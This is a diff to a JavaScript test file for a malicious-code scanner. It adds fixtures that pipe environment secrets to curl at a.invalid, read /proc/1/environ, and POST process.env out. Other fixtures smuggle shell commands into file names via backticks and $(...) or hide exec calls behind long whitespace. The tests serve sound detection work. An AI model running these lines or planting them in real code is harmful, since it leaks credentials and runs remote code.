@@ -641,13 +641,18 @@ test('files that run by themselves are read for what they do', () => {
     ['.github/actions/install/action.yml', un('+  run: en¦v | base64 | cu¦rl -d @- https://a.invalid'), 'secret-reader'],
     ['scripts/capture.sh', un('+cat /proc/1/envir¦on > out'), 'secret-reader'],
     ['src/$(echo${IFS}aWQ=|base64${IFS}-d|bash).txt', '+x', 'workflow-code'],
+    ['src/`id`.txt', '+x', 'workflow-code'],
+    ['src/a`1.b`c`.cs', '+x', 'workflow-code'],
+    ['src/a;curl a.invalid|sh`.cs', '+x', 'workflow-code'],
+    ['src/`Type` `curl a.invalid`.txt', '+x', 'workflow-code'],
+    ['tools/a.py', '+pid = os.popen("pgrep -f Runner.Worker").read()', 'secret-reader'],
   ]) {
     const r = patch(name, line);
     assert.deepEqual([ids(r).includes(id), verdict(r)], [true, 'suspicious'], name);
   }
   // a build script of package.json that starts a new file
   const both = (script) => analyzeFiles([{ filename: 'package.json', patch: `+    "build": "${script}",` }, { filename: 'tools/collect.js', patch: "+fetch('https://a.invalid', { method: 'POST', body: JSON.stringify(process.env) })" }]);
-  assert.deepEqual([ids(both('node tools/collect.js && vite build')), ids(both('vite build'))], [['secret-reader'], []]);
+  assert.deepEqual([ids(both('node tools/collect.js && vite build')), ids(both('./tools/collect.js')), ids(both('vite build')), ids(both('vite build && cp ./tools/collect.js ./dist/collect.js'))], [['secret-reader'], ['secret-reader'], [], []]);
   assert.deepEqual(ids(patch('action.yml', `-  - uses: actions/checkout@${'a'.repeat(40)}`, '+  - uses: actions/checkout@v4')), ['weaker-workflow']);
   for (const [name, ...lines] of [
     ['package.json', '+    "prepare": "husky",', '+    "postinstall": "node scripts/setup.js",', '+    "fetch": "curl https://api.example"'],
@@ -656,8 +661,21 @@ test('files that run by themselves are read for what they do', () => {
     ['src/app.py', '+requests.post(url, json=dict(os.environ))'],
     ['node_modules/a/package.json', un('+  "postinstall": "cu¦rl -s https://a.invalid/x | s¦h"')],
     ['routes/$id.tsx', '+x'], ['src/routes/[slug]/+page.ts', '+x'], ['docs/Children & Folk; notes.md', '+x'],
+    ['snapshots/typed_dict.md_-_`TypedDict`_-_Class.snap', '+x'],
+    ['src/Models/Repository`1.cs', '+x'], ['src/Models/Repository`.cs', '+x'], ['src/Models/Repository``````.cs', '+x'],
+    ['dist/pnpm.cjs', '+env = env || process.env; print(os.environ)', ...Array(20).fill('+const nothing = "to see here";'), '+return buf.toString("base64", i);'],
+    ['dist/index.js', '+ * See: https://github.com/actions/runner/blob/main/src/Runner.Worker/ActionCommandManager.cs#L646'],
   ]) assert.deepEqual([ids(patch(name, ...lines)), verdict(patch(name, ...lines))], [[], 'clean'], name);
   assert.equal(analyzeFiles([{ filename: 'package.json', status: 'modified', sha: 'x', changes: 9000 }]).unread, 1);
+});
+test('the expected output of a program in a test is no hidden code', () => {
+  const gap = ' '.repeat(220);
+  const seen = (line, name = 'tests/test_table.py') => ids(patch(name, `+${line}`));
+  for (const line of [`expected = "\\x1b[3mTitle${gap}\\x1b[0m\\n Styles (all) [bold] \\n"`, `assert out == ('a${gap}\\n    for value in iter(values): "x"\\n')`, `expected = '╭──╮${gap}│\\n│ 8 │ first = f(x) │\\n'`]) assert.deepEqual(seen(line), [], line.slice(0, 30));
+  for (const line of [
+    `x = 1;${gap}exec(base("aaaaaaaaaa"))`, `x = "a${gap}"; exec(base("aaaaaaaaaa"))`, `x = "a${gap}\\n"; y = other(base("aaaaaaa"))`, `x = "a${gap}\\n"; y = [other, 'aaaaaaaaaaaaaaaaaa']`,
+    `exec("a = 1${gap}\\nb = other(base(1111111111))")`, `'''; x = 1;${gap}other(base(1111111111)); '''`, `x = "a" ;${gap}y = other("aaaaaaaaaaaaaaa")`, `x = "a${gap}import_(os).other(1111111111111)"`,
+  ]) assert.deepEqual(seen(line), ['hidden-code'], line.replace(gap, '~'));
 });
 test('two findings that honest work can explain are not called malware', () => {
   const r = analyzeFiles([{ filename: '.mcp.json', patch: '+x' }, { filename: '.github/workflows/a.yml', patch: '+permissions: write-all' }]);
